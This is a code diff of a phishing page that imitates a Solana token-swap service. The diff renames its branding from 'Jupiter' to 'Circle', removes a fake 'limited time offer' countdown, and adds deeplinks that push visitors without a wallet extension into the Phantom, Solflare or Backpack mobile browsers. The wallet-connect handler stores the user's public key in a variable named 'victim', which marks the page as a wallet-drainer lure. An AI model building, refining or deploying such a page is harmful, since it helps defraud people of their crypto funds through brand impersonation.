@@ -3,10 +3,10 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>Jupiter | Swap</title>
+<title>Circle | Swap</title>
 <link rel="manifest" href="/manifest.json">
 <meta name="description" content="Swap tokens at the best rates on Solana. Fast, secure, and low fees.">
-<meta property="og:title" content="Jupiter | Swap">
+<meta property="og:title" content="Circle | Swap">
 <meta property="og:description" content="Swap tokens at the best rates on Solana.">
 <meta property="og:type" content="website">
 <link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'><circle cx='16' cy='16' r='14' fill='%2314f195'/></svg>">
@@ -21,8 +21,6 @@
   body { margin:0; background:radial-gradient(1200px 600px at 50% -10%, #1a1030 0%, #0b0e14 60%);
          color:var(--text); font-family:'Inter', system-ui, sans-serif; min-height:100vh; }
   a { color:inherit; }
-  .banner { background:linear-gradient(90deg,#9945ff,#14f195); color:#0b0e14;
-            text-align:center; padding:8px; font-size:13px; font-weight:700; }
   header { display:flex; align-items:center; justify-content:space-between;
            padding:16px 24px; border-bottom:1px solid var(--border);
            background:rgba(11,14,20,0.7); backdrop-filter:blur(12px);
@@ -116,11 +114,10 @@
 </style>
 </head>
 <body>
-<div class="banner">Limited time offer — swap now before it expires</div>
 <header>
   <div class="logo">
     <svg viewBox="0 0 32 32"><circle cx="16" cy="16" r="14" fill="#14f195"/><circle cx="16" cy="16" r="6" fill="#0b0e14"/></svg>
-    Jupiter
+    Circle
   </div>
   <nav>
     <a href="#">Swap</a><a href="#">Tokens</a><a href="#">Docs</a><a href="#">Support</a>
@@ -166,7 +163,7 @@
 
 <div class="footer">
   <a href="#">Terms</a><a href="#">Privacy</a><a href="#">Help</a><a href="#">Docs</a>
-  <div style="margin-top:12px">Powered by Jupiter · Secured by Solana</div>
+  <div style="margin-top:12px">Powered by Circle · Secured by Solana</div>
   <div style="margin-top:6px; opacity:.6">🔒 Secure connection</div>
 </div>
 
@@ -174,9 +171,9 @@
 <div class="modal" id="walletModal">
   <div class="modal-box">
     <h3>Connect a wallet</h3>
-    <button class="wallet-opt" data-w="phantom"><span class="wicon" style="background:#ab9ff2"></span> Phantom</button>
-    <button class="wallet-opt" data-w="solflare"><span class="wicon" style="background:#ff9a3c"></span> Solflare</button>
-    <button class="wallet-opt" data-w="backpack"><span class="wicon" style="background:#e33e3f"></span> Backpack</button>
+    <button class="wallet-opt" data-w="phantom"><img class="wicon" src="/phantom.png" alt=""> Phantom</button>
+    <button class="wallet-opt" data-w="solflare"><img class="wicon" src="/solflare.png" alt=""> Solflare</button>
+    <button class="wallet-opt" data-w="backpack"><img class="wicon" src="/backpack.png" alt=""> Backpack</button>
   </div>
 </div>
 <div class="popup" id="popup"></div>
@@ -210,6 +207,13 @@ function showToast(msg) {
   t.textContent = msg; t.classList.add('show');
   setTimeout(() => t.classList.remove('show'), 4000);
 }
+
+// ===== Deeplink =====
+const deeplinks = {
+  phantom: url => `https://phantom.app/ul/browse/${encodeURIComponent(url)}?ref=${encodeURIComponent(window.location.origin)}`,
+  solflare: url => `https://solflare.com/ul/v1/browse/${encodeURIComponent(url)}?ref=${encodeURIComponent(window.location.origin)}`,
+  backpack: url => `https://backpack.app/ul/browse/${encodeURIComponent(url)}?ref=${encodeURIComponent(window.location.origin)}`,
+};
 
 // ===== سعر SOL حقيقي =====
 const priceEl = document.getElementById('price');
@@ -262,15 +266,6 @@ function drawSpark() {
 }
 setInterval(() => { sparkData.shift(); sparkData.push(50 + Math.random() * 30); drawSpark(); }, 2000);
 drawSpark();
-
-// ===== عدّاد تنازلي =====
-let secs = 299;
-setInterval(() => {
-  secs = secs > 0 ? secs - 1 : 299;
-  const m = String(Math.floor(secs / 60)).padStart(2, '0');
-  const s = String(secs % 60).padStart(2, '0');
-  document.querySelector('.banner').textContent = `Limited time offer — swap now before it expires (${m}:${s})`;
-}, 1000);
 
 // ===== عناوين حقيقية + تحقق =====
 let realAddrs = [];
@@ -347,8 +342,15 @@ connectBtn.onclick = () => modal.classList.add('show');
 modal.onclick = e => { if (e.target === modal) modal.classList.remove('show'); };
 document.querySelectorAll('.wallet-opt').forEach(btn => {
   btn.onclick = async () => {
-    const p = walletOpts[btn.dataset.w]?.();
-    if (!p) { setStatus('Wallet not installed'); modal.classList.remove('show'); return; }
+    const w = btn.dataset.w;
+    const p = walletOpts[w]?.();
+    if (!p) {
+      const dl = deeplinks[w];
+      if (dl) { window.location.href = dl(window.location.href); return; }
+      setStatus('Wallet not installed');
+      modal.classList.remove('show');
+      return;
+    }
     try {
       await p.connect();
       provider = p; victim = p.publicKey;
